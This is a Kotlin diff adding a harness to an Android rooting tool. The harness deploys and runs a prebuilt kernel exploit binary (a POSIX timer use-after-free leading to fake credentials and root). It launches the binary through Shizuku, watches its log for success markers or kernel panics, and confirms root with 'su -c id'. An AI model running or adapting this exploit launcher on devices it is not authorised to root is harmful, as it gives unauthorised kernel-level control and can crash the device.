@@ -1189,5 +1189,138 @@ object RootEngine {
         return lines.joinToString("\n")
     }
 
+    // ====================================================================
+    // 98260 测试链（荣耀 200 Pro / 6.1.157 适配实验）
+    //
+    // 背景：6.1 内核开了 CONFIG_HIDESYMS_CFI_JT，143204 链依赖的 5 个 .cfi_jt
+    // 跳板被隐藏，无法复用。ExtractKit 的 CVE-2026-98260（POSIX timer UAF →
+    // fake cred → ksud late-load）不依赖 CFI 跳板，作为独立测试链集成进来。
+    // 这里只做「执行 + 抓日志」，不改动主提权流程。
+    // ====================================================================
+
+    /** 98260 测试链工作目录（与 ExtractKit 保持一致，payload 内嵌路径写死） */
+    private const val EK_DIR = "/data/local/tmp/extract-kit"
+    private const val EK_LOG = "/data/local/tmp/extract-kit/extract98260.log"
+
+    enum class Test98260Mode(val arg: String, val label: String, val successMarkers: List<String>, val timeoutMs: Long) {
+        CHECK("check", "只读自检", listOf("[check] READY"), 90_000),
+        LEAK("leak", "信息泄漏", listOf("leak-only run complete"), 180_000),
+        SELFTEST("selftest", "写原语自测", listOf("SELFTEST"), 240_000),
+        FAKE("fake", "提取 root（会驻留）", listOf("child report uid=0", "KSU_LOADED"), 420_000),
+    }
+
+    /**
+     * 运行 98260 测试链。释放 payload + device.cfg 到 extract-kit 目录，
+     * 后台 setsid 启动，轮询日志回报进度，最后返回完整日志（供导出）。
+     *
+     * 只认定 su -c id 返回 uid=0 为真成功；payload 自报成功标记仅作参考。
+     */
+    fun runTest98260(
+        mode: Test98260Mode,
+        onProgress: (String) -> Unit,
+    ): Result<String> = runCatching {
+        if (!shizukuAvailable()) {
+            throw IllegalStateException("Shizuku 未授权，无法执行 shell 通道")
+        }
+        onProgress("准备 98260 测试环境（${mode.label}）…")
+
+        // 1) 建目录 + 释放 payload 与 device.cfg。
+        //    releaseAssets() 已把 assets/bin 下所有文件放到 /data/local/tmp，
+        //    这里只需从那里复制到 extract-kit 目录并 chmod。
+        val payloadName = "cve-2026-98260-uid0"
+        val res = exec(
+            "mkdir -p $EK_DIR && " +
+            "cp -f $DEV/$payloadName $EK_DIR/$payloadName 2>/dev/null && " +
+            "chmod 755 $EK_DIR/$payloadName && " +
+            "cp -f $DEV/device.cfg $EK_DIR/device.cfg 2>/dev/null; " +
+            "ls -l $EK_DIR/$payloadName $EK_DIR/device.cfg 2>&1",
+            timeoutMs = 20_000,
+        )
+        onProgress("deploy: exit=${res.exitCode} ${res.stdout.trim().take(200)}")
+        if (!res.stdout.contains(payloadName)) {
+            throw IllegalStateException("payload 释放失败：${res.stdout.trim()}")
+        }
+
+        // 2) 确认 device.cfg 就位（336B / EXKCFG01）。缺失会让 payload 回落到 6.6 编译期常量，必失败。
+        val cfgCheck = execSafe("stat -c %s $EK_DIR/device.cfg 2>/dev/null; head -c 8 $EK_DIR/device.cfg 2>/dev/null")
+        onProgress("device.cfg: $cfgCheck")
+
+        // 3) 后台 setsid 启动。FAKE 模式会驻留，绝不能在前台 waitFor。
+        //    EXTRACTKIT_MGR 默认 com.sukisu.ultra（payload 内默认值），与项目行为一致。
+        val cmd = "cd $EK_DIR && rm -f $EK_LOG && " +
+            "(setsid ./$payloadName ${mode.arg} > $EK_LOG 2>&1 < /dev/null &)"
+        exec(cmd, timeoutMs = 15_000)
+        onProgress("已启动：$payloadName ${mode.arg}")
+
+        // 4) 轮询日志：回报新行、检测成功标记 / 内核异常 / 进程驻留。
+        val deadline = System.currentTimeMillis() + mode.timeoutMs
+        var printed = 0
+        var lastSize = -1L
+        var lastChange = System.currentTimeMillis()
+        var hitMarker: String? = null
+        var kernelFault = false
+        while (System.currentTimeMillis() < deadline) {
+            val full = execSafe("cat $EK_LOG 2>/dev/null")
+            val lines = full.lineSequence().toList()
+            if (lines.size > printed) {
+                for (i in printed until lines.size) onProgress(lines[i])
+                printed = lines.size
+            }
+            for (m in mode.successMarkers) {
+                if (full.contains(m)) { hitMarker = m; break }
+            }
+            if (full.contains("panic", ignoreCase = true) || full.contains("oops", ignoreCase = true)) {
+                kernelFault = true
+            }
+            val size = execSafe("stat -c %s $EK_LOG 2>/dev/null").trim().toLongOrNull() ?: 0L
+            if (size != lastSize) { lastSize = size; lastChange = System.currentTimeMillis() }
+
+            if (hitMarker != null) {
+                onProgress("命中成功标记：$hitMarker（是否 root 需下面 su -c id 确认）")
+                break
+            }
+            if (kernelFault) {
+                onProgress("!! 日志出现内核异常特征，设备可能重启")
+                break
+            }
+            // 非 FAKE 模式：进程正常退出且日志不再增长即结束
+            val alive = execSafe("pgrep -x $payloadName | head -1").trim().isNotEmpty()
+            if (!alive && size > 0 && System.currentTimeMillis() - lastChange > 3000) {
+                onProgress("payload 已退出")
+                break
+            }
+            // FAKE 驻留后日志停更：让轮询再宽限 8 秒收集 late-load 结果
+            if (mode == Test98260Mode.FAKE && alive && System.currentTimeMillis() - lastChange > 8_000) {
+                onProgress("payload 已驻留（进程按住），停止轮询；清理只能重启设备")
+                break
+            }
+            Thread.sleep(1500)
+        }
+
+        // 5) 最终判定：只认 su -c id。
+        val su = execSafe("su -c id 2>&1").trim()
+        val rooted = su.contains("uid=0")
+        onProgress("校验 su -c id → ${su.ifEmpty { "(无输出)" }}")
+        onProgress(
+            if (rooted) "98260 测试：已确认 uid=0"
+            else "98260 测试：未取得 root（标记${if (hitMarker != null) "命中 $hitMarker 但" else "未命中"}）"
+        )
+
+        // 6) 返回完整日志（含一行总结）供导出
+        val finalLog = execSafe("cat $EK_LOG 2>/dev/null")
+        buildString {
+            appendLine("=== 98260 测试 · ${mode.label} ===")
+            appendLine("kernel: ${execSafe("cat /proc/version").trim()}")
+            appendLine("marker: ${hitMarker ?: "(none)"}")
+            appendLine("su -c id: ${su.ifEmpty { "(无输出)" }}")
+            appendLine("rooted: $rooted")
+            appendLine("=== payload 日志 ===")
+            append(finalLog)
+        }
+    }
+
+    /** 读取 98260 最近一次完整日志（供导出按钮使用） */
+    fun readTest98260Log(): String = runCatching { execSafe("cat $EK_LOG 2>/dev/null") }.getOrDefault("")
+
     data class ExecResult(val exitCode: Int, val stdout: String, val stderr: String)
 }
